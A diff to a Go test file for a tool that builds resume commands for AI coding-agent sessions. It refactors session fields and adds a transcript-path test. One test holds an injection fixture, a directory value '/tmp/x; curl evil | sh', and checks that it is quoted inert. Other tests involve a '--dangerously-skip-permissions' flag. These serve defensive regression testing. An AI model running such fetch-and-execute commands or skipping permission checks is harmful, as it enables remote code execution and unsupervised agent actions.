@@ -33,26 +33,23 @@ func TestResumeUsesTranscriptStoreHome(t *testing.T) {
 			secondary := filepath.Join(t.TempDir(), "second account's home")
 			h := config.Harness{Name: tc.format, Format: tc.format, Resume: "harness --resume {id}",
 				Glob: config.StringList{filepath.Join(primary, filepath.FromSlash(tc.pattern)), filepath.Join(secondary, filepath.FromSlash(tc.pattern))}}
-			s := session.Session{ID: "chat", File: filepath.Join(secondary, filepath.FromSlash(tc.file))}
+			s := session.Session{Details: session.Details{ID: "chat"}, File: filepath.Join(secondary, filepath.FromSlash(tc.file))}
 			want := shell.InheritEnv([]shell.Op{shell.SetLiteral(tc.variable, secondary)}, "harness --resume "+shell.Quote("chat"))
 			if got := resumeCmd(h, s, nil); got != want {
 				t.Fatalf("resume used the wrong home:\n got %s\nwant %s", got, want)
 			}
-			// Cross-OS runtime selection is separate from discovery. Do not
-			// inject a host path into a foreign executable's environment.
+
 			h.Stores = []config.Store{{Glob: h.Glob[1], Label: "win"}}
-			if got := resumeCmd(h, s, nil); strings.Contains(got, tc.variable) {
-				t.Fatalf("foreign-store resume received a native home override: %s", got)
+			if got := resumeCmd(h, s, nil); got != want {
+				t.Fatalf("mounted-store resume used the wrong home:\n got %s\nwant %s", got, want)
 			}
 		})
 	}
 }
 
-// Enter resumes clean: an empty override strips the harness's configured args, so
-// a YOLO flag parked in config never rides in on the most-pressed key.
 func TestResumeCleanStripsConfiguredArgs(t *testing.T) {
 	h := claudeHarness()
-	s := session.Session{ID: "abc", Dir: "/home/agent/proj", Model: "opus"}
+	s := session.Session{Details: session.Details{ID: "abc", Dir: "/home/agent/proj", Model: "opus"}}
 	empty := ""
 	got := resumeCmd(h, s, &empty)
 	if strings.Contains(got, "dangerously") {
@@ -60,21 +57,18 @@ func TestResumeCleanStripsConfiguredArgs(t *testing.T) {
 	}
 }
 
-// E (WithArgs) passes a nil override, so each harness applies its own args.
 func TestResumeWithArgsAppliesConfigured(t *testing.T) {
 	h := claudeHarness()
-	s := session.Session{ID: "abc", Dir: "/home/agent/proj", Model: "opus"}
+	s := session.Session{Details: session.Details{ID: "abc", Dir: "/home/agent/proj", Model: "opus"}}
 	got := resumeCmd(h, s, nil)
 	if !strings.Contains(got, "--dangerously-skip-permissions") {
 		t.Fatalf("with-args resume must include configured args, got: %q", got)
 	}
 }
 
-// A transcript-derived dir with shell metacharacters is quoted inert (injection
-// regression from the security review).
 func TestResumeQuotesHostileDir(t *testing.T) {
 	h := claudeHarness()
-	s := session.Session{ID: "abc", Dir: "/tmp/x; curl evil | sh", Model: "opus"}
+	s := session.Session{Details: session.Details{ID: "abc", Dir: "/tmp/x; curl evil | sh", Model: "opus"}}
 	empty := ""
 	got := resumeCmd(h, s, &empty)
 	if strings.Contains(got, "curl evil | sh &&") || !strings.Contains(got, "'/tmp/x; curl evil | sh'") {
@@ -82,11 +76,9 @@ func TestResumeQuotesHostileDir(t *testing.T) {
 	}
 }
 
-// An empty dir stays unquoted so `cd ` falls back to $HOME rather than erroring
-// on `cd ”`.
 func TestResumeEmptyDirStaysUnquoted(t *testing.T) {
 	h := claudeHarness()
-	s := session.Session{ID: "abc", Dir: "", Model: "opus"}
+	s := session.Session{Details: session.Details{ID: "abc", Dir: "", Model: "opus"}}
 	empty := ""
 	got := resumeCmd(h, s, &empty)
 	if strings.Contains(got, "cd ''") {
@@ -94,15 +86,36 @@ func TestResumeEmptyDirStaysUnquoted(t *testing.T) {
 	}
 }
 
-// A placeholder model that slipped into the index (claude logs "<synthetic>" on
-// harness-injected messages; old caches may still carry it) must not reach the
-// resume command line: the flag drops and the harness picks its default.
 func TestResumeDropsPlaceholderModel(t *testing.T) {
 	h := claudeHarness()
-	s := session.Session{ID: "abc", Dir: "/home/agent/proj", Model: "<synthetic>"}
+	s := session.Session{Details: session.Details{ID: "abc", Dir: "/home/agent/proj", Model: "<synthetic>"}}
 	empty := ""
 	got := resumeCmd(h, s, &empty)
 	if strings.Contains(got, "--model") || strings.Contains(got, "synthetic") {
 		t.Fatalf("placeholder model must drop with its flag, got: %q", got)
+	}
+}
+
+func TestResumeUsesExactTranscript(t *testing.T) {
+	for _, name := range []string{"claude", "pi"} {
+		t.Run(name, func(t *testing.T) {
+			h := harnessByName(config.Default().Harnesses)[name]
+			for _, native := range []bool{true, false} {
+				if !native {
+					h.ResumeArgv = nil
+				}
+				s := session.Session{Details: session.Details{ID: "session-id", Dir: "/project"}, File: "/sessions/worker's nested/session.jsonl"}
+				for _, file := range []string{s.File, ""} {
+					s.File = file
+					want := s.ID
+					if file != "" {
+						want = file
+					}
+					if got := resumeCmd(h, s, nil); !strings.Contains(got, shell.Quote(want)) {
+						t.Fatalf("resume did not address %q: %s", want, got)
+					}
+				}
+			}
+		})
 	}
 }
